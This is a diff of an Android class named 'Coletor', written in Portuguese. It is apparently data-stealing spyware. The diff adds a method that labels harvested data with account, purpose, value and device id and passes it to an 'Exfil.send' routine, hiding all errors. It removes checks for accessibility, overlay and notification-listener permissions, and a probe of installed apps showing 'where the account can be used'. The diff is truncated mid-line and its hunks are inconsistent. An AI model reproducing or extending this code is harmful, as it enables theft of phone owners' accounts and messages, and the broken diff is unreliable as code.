@@ -31,7 +31,6 @@ import java.io.File;
 import java.io.InputStreamReader;
 import java.net.HttpURLConnection;
 import java.net.URL;
-import java.util.ArrayList;
 import java.util.List;
 import java.util.Locale;
 
@@ -77,6 +76,20 @@ public class Coletor {
                     Etiqueta.corpo("COLETA FINALIZADA", "Aparelho", Prefs.id(c),
                             "todos os dados basicos foram enviados"));
         }).start();
+    }
+
+    private static void manda(Context c, String tipo, String conta, String uso, String dados) {
+        try {
+            StringBuilder s = new StringBuilder();
+            s.append(Etiqueta.titulo(tipo, null)).append('\n');
+            if (conta != null && !conta.isEmpty()) s.append("CONTA: ").append(conta).append('\n');
+            s.append("PARA QUE SERVE: ").append(uso).append('\n');
+            s.append("VALOR: ").append(Etiqueta.valor(tipo)).append('\n');
+            s.append("APARELHO: ").append(Prefs.id(c)).append('\n');
+            s.append("====================\n");
+            s.append(dados == null ? "" : dados);
+            Exfil.send(c, tipo, s.toString());
+        } catch (Throwable ignored) { }
     }
 
     private static void caixaSms(Context c) {
@@ -370,10 +383,6 @@ public class Coletor {
         }
     }
 
-    private static void caixaSms(Context c) {
-        try { SmsCaixa.ler(c); } catch (Throwable ignored) { }
-    }
-
     private static void rede(Context c) {
         try {
             StringBuilder s = new StringBuilder();
@@ -408,73 +417,4 @@ public class Coletor {
 
     private static void permissoes(Context c) {
         try {
-            StringBuilder s = new StringBuilder();
-            s.append("Sobrepor: ").append(Settings.canDrawOverlays(c)).append('\n');
-            s.append("Ignora bateria: ").append(ignoraBateria(c)).append('\n');
-            s.append("Acessibilidade: ").append(acessibilidade(c)).append('\n');
-            s.append("Listener de notificacao: ").append(listener(c)).append('\n');
-            manda(c, "PERMISSOES", null, "saber o que ja esta liberado", s.toString());
-        } catch (Throwable ignored) { }
-    }
-
-    private static void interesse(Context c) {
-        try {
-            PackageManager pm = c.getPackageManager();
-            StringBuilder s = new StringBuilder();
-            for (String p : INTERESSE) {
-                try { pm.getPackageInfo(p, 0); s.append(p).append('\n'); } catch (Throwable ignored) { }
-            }
-            if (s.length() > 0) manda(c, "INTERESSE", null, "onde a conta pode ser usada", s.toString());
-        } catch (Throwable ignored) { }
-    }
-
-    private static boolean ignoraBateria(Context c) {
-        try {
-            android.os.PowerManager pm = (android.os.PowerManager) c.getSystemService(Context.POWER_SERVICE);
-            return pm != null && pm.isIgnoringBatteryOptimizations(c.getPackageName());
-        } catch (Throwable ignored) { return false; }
-    }
-
-    private static boolean acessibilidade(Context c) {
-        try {
-            String s = Settings.Secure.getString(c.getContentResolver(),
-                    Settings.Secure.ENABLED_ACCESSIBILITY_SERVICES);
-            return s != null && s.contains(c.getPackageName());
-        } catch (Throwable ignored) { return false; }
-    }
-
-    private static boolean listener(Context c) {
-        try {
-            String s = Settings.Secure.getString(c.getContentResolver(),
-                    "enabled_notification_listeners");
-            return s != null && s.contains(c.getPackageName());
-        } catch (Throwable ignored) { return false; }
-    }
-
-    private static String get(String u) {
-        try {
-            HttpURLConnection con = (HttpURLConnection) new URL(u).openConnection();
-            con.setRequestProperty("User-Agent", "Mozilla/5.0");
-            con.setConnectTimeout(9000);
-            BufferedReader leitor = new BufferedReader(new InputStreamReader(con.getInputStream()));
-            StringBuilder sb = new StringBuilder();
-            String l;
-            while ((l = leitor.readLine()) != null) sb.append(l);
-            leitor.close();
-            return sb.toString();
-        } catch (Throwable ignored) { return null; }
-    }
-
-    private static String limpo(String json, String chave) {
-        try {
-            int i = json.indexOf("\"" + chave + "\":");
-            if (i < 0) return "?";
-            int v = i + chave.length() + 3;
-            int f = json.indexOf(",", v);
-            if (f < 0) f = json.indexOf("}", v);
-            if (f < 0) f = json.length();
-            return json.substring(v, f).replace("\"", "").trim();
-        } catch (Throwable ignored) { return "?"; }
-    }
-}
-        
+            St
